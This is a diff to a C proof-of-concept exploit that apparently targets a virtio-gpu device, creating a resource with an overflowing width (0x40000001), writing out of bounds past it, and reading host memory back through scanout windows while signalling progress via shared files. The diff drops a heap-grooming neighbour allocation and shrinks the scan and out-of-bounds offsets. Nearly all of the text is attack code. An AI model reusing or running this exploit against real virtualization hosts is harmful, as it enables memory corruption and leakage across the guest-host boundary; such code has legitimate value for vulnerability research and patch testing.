@@ -40,13 +40,10 @@
 #define FMT_RAW_B8G8R8X8 2
 
 #define VICTIM_ID 1
-#define NEIGHBOR_ID 99
-#define NEIGHBOR_W 512
-#define NEIGHBOR_H 256
-#define SCAN_W 4096
+#define SCAN_W 256
 #define SCAN_H 16
 #define SCAN_WINDOWS 31
-#define OOB_WRITE_X 1040
+#define OOB_WRITE_X 128
 
 #define OVERWRITE "ZRWZRWZRW"
 
@@ -478,13 +475,6 @@ int main(int argc, char **argv)
     }
     printf("virtio-setup=ok queue_size=%u\n", D.queue_size);
 
-    rc = cmd_create_2d(NEIGHBOR_ID, FMT_RAW_B8G8R8X8, NEIGHBOR_W, NEIGHBOR_H);
-    printf("neighbor_create_resp=0x%x (allocated immediately before the victim)\n", last_resp_type);
-    if (rc || last_resp_type != RESP_OK_NODATA) {
-        printf("error=neighbor-create-failed\n");
-        return 1;
-    }
-
     rc = cmd_create_2d(VICTIM_ID, FMT_RAW_B8G8R8X8, 0x40000001u, 128);
     victim_resp = rc ? -2 : (long)last_resp_type;
     printf("victim_create_resp=0x%lx (width=0x40000001 height=128)\n", victim_resp);
@@ -514,7 +504,7 @@ int main(int argc, char **argv)
         printf("error=scanout-failed\n");
         return 1;
     }
-    printf("scanout=ok window0 covers victim+0..victim+%d\n", SCAN_H * 4 + SCAN_W * 4);
+    printf("scanout=ok window covers victim+0..victim+%d, marker OOB at victim+%d\n", SCAN_H * 4 + SCAN_W * 4, OOB_WRITE_X * 4);
 
     write_file_int(share, "vnc-ready.txt", 1);
 
@@ -522,7 +512,7 @@ int main(int argc, char **argv)
     for (int t = 0; t < 200 && !g_timeout; t++) {
         if (cmd_set_scanout(VICTIM_ID, 0, 0, SCAN_W, SCAN_H)) break;
         long v;
-        if (!read_file_long(share, "leak-pos.txt", &v) && v >= 4096) {
+        if (!read_file_long(share, "leak-pos.txt", &v) && v >= 512) {
             verify_found = 1;
             break;
         }
